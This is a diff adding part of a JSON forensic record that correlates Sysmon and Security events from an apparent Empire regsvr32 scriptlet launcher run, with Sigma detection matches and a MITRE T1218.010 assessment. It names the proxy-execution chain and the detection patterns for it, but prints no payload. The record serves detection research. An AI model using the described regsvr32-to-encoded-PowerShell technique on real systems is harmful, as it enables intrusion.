+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ]
+    },
+    {
+      "fact_id": "process-network-timeline",
+      "subject": "process-1356a3e1f91322ca",
+      "predicate": "process_network_correlation",
+      "object": "ordered_observations",
+      "attributes": {
+        "source_observations": [],
+        "timeline": [
+          {
+            "kind": "process_creation",
+            "timestamp": "2020-07-22T03:27:53.548000Z",
+            "process_key": "process-1356a3e1f91322ca",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:97"
+              },
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:219"
+              }
+            ]
+          },
+          {
+            "kind": "process_creation",
+            "timestamp": "2020-07-22T03:27:54.604000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:224"
+              },
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:283"
+              }
+            ]
+          },
+          {
+            "kind": "process_creation",
+            "timestamp": "2020-07-22T03:27:54.609000Z",
+            "process_key": "process-73835839c8774e70",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:240"
+              },
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:296"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:27:55.955000Z",
+            "process_key": "process-1356a3e1f91322ca",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1001"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:27:57.014000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1189"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:27:57.015000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1192"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:27:58.011000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1213"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:04.036000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1284"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:09.056000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1323"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:13.084000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1363"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:19.115000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1401"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:24.161000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:1437"
+              }
+            ]
+          },
+          {
+            "kind": "network_connection",
+            "timestamp": "2020-07-22T03:28:28.429000Z",
+            "process_key": "process-1a7b3c442952cc5a",
+            "source_references": [
+              {
+                "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+                "raw_record_ref": "jsonl:line:2154"
+              }
+            ]
+          }
+        ],
+        "correlation_policy": {
+          "creation_view_tolerance_seconds": 2.0,
+          "pid_fallback_max_seconds": 120.0,
+          "guid_with_conflicting_image_or_lifetime": "reject",
+          "pid_reuse": "stop_at_next_creation_or_exit",
+          "ambiguous": "retain_separately"
+        },
+        "ambiguous_link_count": 0,
+        "background_connections_excluded": 1,
+        "unresolved_connections_not_forced": 14
+      },
+      "status": "inferred",
+      "evidence_ids": [],
+      "source_references": []
+    }
+  ],
+  "relationships": [
+    {
+      "relationship_id": "spawn-process-1356a3e1f91322ca",
+      "relationship_type": "process_spawn",
+      "source_entity_id": "external-parent-f4ce0cf17a05c444",
+      "target_entity_id": "process-1356a3e1f91322ca",
+      "status": "observed",
+      "attributes": {
+        "parent_link_basis": "reported_parent_in_child_creation"
+      },
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        }
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ]
+    },
+    {
+      "relationship_id": "spawn-process-1a7b3c442952cc5a",
+      "relationship_type": "process_spawn",
+      "source_entity_id": "process-1356a3e1f91322ca",
+      "target_entity_id": "process-1a7b3c442952cc5a",
+      "status": "observed",
+      "attributes": {
+        "parent_link_basis": "host_guid_lifetime"
+      },
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ]
+    },
+    {
+      "relationship_id": "spawn-process-73835839c8774e70",
+      "relationship_type": "process_spawn",
+      "source_entity_id": "process-1a7b3c442952cc5a",
+      "target_entity_id": "process-73835839c8774e70",
+      "status": "observed",
+      "attributes": {
+        "parent_link_basis": "host_guid_lifetime"
+      },
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296"
+        }
+      ],
+      "evidence_ids": [
+        "creation-process-73835839c8774e70"
+      ]
+    },
+    {
+      "relationship_id": "connected-process-1356a3e1f91322ca",
+      "relationship_type": "connected_to",
+      "source_entity_id": "process-1356a3e1f91322ca",
+      "target_entity_id": "endpoint-c75f06bcf0f0d60d",
+      "status": "inferred",
+      "attributes": {
+        "evidence_layer": "inferred_correlation",
+        "connection_summary": {
+          "process_key": "process-1356a3e1f91322ca",
+          "process_name": "C:\\Windows\\System32\\regsvr32.exe",
+          "observation_count": 1,
+          "destinations": [
+            {
+              "ip": "10.10.10.5",
+              "port": 8444,
+              "observations": 1
+            }
+          ],
+          "start": "2020-07-22T03:27:55.955000Z",
+          "end": "2020-07-22T03:27:55.955000Z",
+          "correlation_basis": "host_guid_lifetime",
+          "assessment": "suspicious_network_context_not_confirmed_C2"
+        }
+      },
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ],
+      "evidence_ids": [
+        "connections-process-1356a3e1f91322ca"
+      ]
+    },
+    {
+      "relationship_id": "connected-process-1a7b3c442952cc5a",
+      "relationship_type": "connected_to",
+      "source_entity_id": "process-1a7b3c442952cc5a",
+      "target_entity_id": "endpoint-86770fc516c81dd9",
+      "status": "inferred",
+      "attributes": {
+        "evidence_layer": "inferred_correlation",
+        "connection_summary": {
+          "process_key": "process-1a7b3c442952cc5a",
+          "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "observation_count": 9,
+          "destinations": [
+            {
+              "ip": "10.10.10.5",
+              "port": 80,
+              "observations": 9
+            }
+          ],
+          "start": "2020-07-22T03:27:57.014000Z",
+          "end": "2020-07-22T03:28:28.429000Z",
+          "correlation_basis": "host_guid_lifetime",
+          "assessment": "suspicious_network_context_not_confirmed_C2"
+        }
+      },
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ],
+      "evidence_ids": [
+        "connections-process-1a7b3c442952cc5a"
+      ]
+    }
+  ],
+  "evidence": [
+    {
+      "evidence_id": "creation-process-1356a3e1f91322ca",
+      "evidence_type": "process_creation",
+      "summary": "powershell.exe created regsvr32.exe; Security/Sysmon observations describe one creation.",
+      "status": "observed",
+      "observations": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "1",
+          "timestamp": "2020-07-22T03:27:53.548000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219",
+          "provider": "Microsoft-Windows-Security-Auditing",
+          "event_id": "4688",
+          "timestamp": "2020-07-22T03:27:53.590000Z"
+        }
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        }
+      ]
+    },
+    {
+      "evidence_id": "creation-process-1a7b3c442952cc5a",
+      "evidence_type": "process_creation",
+      "summary": "regsvr32.exe created powershell.exe; Security/Sysmon observations describe one creation.",
+      "status": "observed",
+      "observations": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "1",
+          "timestamp": "2020-07-22T03:27:54.604000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283",
+          "provider": "Microsoft-Windows-Security-Auditing",
+          "event_id": "4688",
+          "timestamp": "2020-07-22T03:27:54.620000Z"
+        }
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ]
+    },
+    {
+      "evidence_id": "creation-process-73835839c8774e70",
+      "evidence_type": "process_creation",
+      "summary": "powershell.exe created conhost.exe; Security/Sysmon observations describe one creation.",
+      "status": "observed",
+      "observations": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "1",
+          "timestamp": "2020-07-22T03:27:54.609000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296",
+          "provider": "Microsoft-Windows-Security-Auditing",
+          "event_id": "4688",
+          "timestamp": "2020-07-22T03:27:54.624000Z"
+        }
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:240"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:296"
+        }
+      ]
+    },
+    {
+      "evidence_id": "connections-process-1356a3e1f91322ca",
+      "evidence_type": "network_connection",
+      "summary": "Observed process-bound Sysmon connections; not HTTP completion, transferred content, confirmed C2 or exfiltration bytes.",
+      "status": "observed",
+      "observations": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:27:55.955000Z"
+        }
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1001"
+        }
+      ]
+    },
+    {
+      "evidence_id": "connections-process-1a7b3c442952cc5a",
+      "evidence_type": "network_connection",
+      "summary": "Observed process-bound Sysmon connections; not HTTP completion, transferred content, confirmed C2 or exfiltration bytes.",
+      "status": "observed",
+      "observations": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:27:57.014000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:27:57.015000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:27:58.011000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:04.036000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:09.056000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:13.084000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:19.115000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:24.161000Z"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154",
+          "provider": "Microsoft-Windows-Sysmon",
+          "event_id": "3",
+          "timestamp": "2020-07-22T03:28:28.429000Z"
+        }
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1189"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1192"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1213"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1284"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1323"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1363"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1401"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:1437"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:2154"
+        }
+      ]
+    }
+  ],
+  "sigma_findings": [
+    {
+      "finding_id": "sigma-2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+      "rule_id": "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+      "rule_title": "Potentially Suspicious Regsvr32 HTTP IP Pattern",
+      "rule_sha256": "5ed0c24908eb092479cb93eecc3dc212e5c1b5a573d74b18a8322d86e8eae771",
+      "status": "candidate",
+      "observation_match_ids": [
+        "jsonl:line:97",
+        "jsonl:line:219"
+      ],
+      "behavior_match_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        }
+      ],
+      "caveats": [
+        "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+      ]
+    },
+    {
+      "finding_id": "sigma-6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+      "rule_id": "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+      "rule_title": "Potentially Suspicious Child Process Of Regsvr32",
+      "rule_sha256": "53bc06be29973d961a958f66b6640a8c8bfe04c4eb8e2bf385b14ee8a3b14380",
+      "status": "candidate",
+      "observation_match_ids": [
+        "jsonl:line:224",
+        "jsonl:line:283"
+      ],
+      "behavior_match_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "evidence_ids": [
+        "creation-process-1a7b3c442952cc5a"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:224"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:283"
+        }
+      ],
+      "caveats": [
+        "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+      ]
+    },
+    {
+      "finding_id": "sigma-ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+      "rule_id": "ab37a6ec-6068-432b-a64e-2c7bf95b1d22",
+      "rule_title": "Scripting/CommandLine Process Spawned Regsvr32",
+      "rule_sha256": "14ca4424714aceb1836053f17196e1bb347f9593f8f615e841d7971cc570a8bc",
+      "status": "candidate",
+      "observation_match_ids": [
+        "jsonl:line:97",
+        "jsonl:line:219"
+      ],
+      "behavior_match_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "evidence_ids": [
+        "creation-process-1356a3e1f91322ca"
+      ],
+      "source_references": [
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:97"
+        },
+        {
+          "source_file": "empire_launcher_sct_regsvr32_2020-07-21232741.json",
+          "raw_record_ref": "jsonl:line:219"
+        }
+      ],
+      "caveats": [
+        "Raw-field tri-state subset; matches are detection hypotheses, not attack success. Unknown selections/exclusions remain indeterminate."
+      ]
+    }
+  ],
+  "mitre_assessments": [
+    {
+      "assessment_id": "assessment-T1218-010",
+      "external_id": "T1218.010",
+      "stix_id": "attack-pattern--b97f1d35-4249-4486-a6b5-ee60ccf24fab",
+      "name": "Regsvr32",
+      "origin": "evidence_review",
+      "status": "candidate",
+      "evidence_support": "supported_by_observed_behavior",
+      "supporting_evidence_ids": [
+        "creation-process-1356a3e1f91322ca",
+        "creation-process-1a7b3c442952cc5a",
+        "creation-process-73835839c8774e70"
+      ],
+      "supporting_sigma_rule_ids": [
+        "2dd2c217-bf68-437a-b57c-fe9fd01d5de8",
+        "6f0947a4-1c5e-4e0d-8ac7-53159b8f23ca",
+        "ab37a6ec-6068-432b-a64e-2c7bf95b1d22"
+      ],
+      "rationale": "HTTP scriptlet regsvr32 command and parent/child evidence support suspected system binary proxy execution. Network endpoints do not prove C2 purpose.",
+      "review_status": "needs_review"
+    }
+  ],
+  "summary": {
+    "observed_behavior": [
+      "PowerShell parent → regsvr32 HTTP /i scriptlet command with /n → encoded PowerShell child; observed regsvr32 port8444 and child PowerShell port80 connections."
+    ],
+    "key_entities": [
+      "process-1356a3e1f91322ca",
+      "external-parent-f4ce0cf17a05c444",
+      "process-1a7b3c442952cc5a",
+      "process-73835839c8774e70",
+      "endpoint-c75f06bcf0f0d60d",
+      "endpoint-86770fc516c81dd9"
+    ],
+    "key_relationships": [
+      "spawn-process-1356a3e1f91322ca",
+      "spawn-process-1a7b3c442952cc5a",
+      "spawn-process-73835839c8774e70",
+      "connected-process-1356a3e1f91322ca",
+      "connected-process-1a7b3c442952cc5a"
+    ],
+    "limitations": [
+      "Connections and command URL do not establish HTTP completion, response content, confirmed C2 purpose, exfiltration or bytes transferred.",
+      "Network and process identity links are inferred from host/GUID/lifetime; PID fallback stops at next creation/exit and has a bounded age. Ambiguous links remain separate.",
+      "Source timestamp conflicts are preserved. Canonical timestamps are not timezone-corrected. Security 5156 is inventoried separately, not counted again as Sysmon connection observations."
+    ]
+  },
+  "queryable_dimensions": [
+    "entity",
+    "evidence",
+    "fact",
+    "relationship",
+    "provenance",
+    "limitation",
+    "sigma_rule",
+    "mitre_technique",
+    "cti_context",
+    "authentication",
+    "network",
+    "process"
+  ],
+  "review": {
+    "review_status": "pending_human_review",
+    "reviewer": null,
+    "reviewed_at": null,
+    "decisions": [],
+    "notes": [
+      "Research drafts are runnable without human approval. Approval is separate from evidence status."
+    ]
+  },
+  "warnings": []
+}
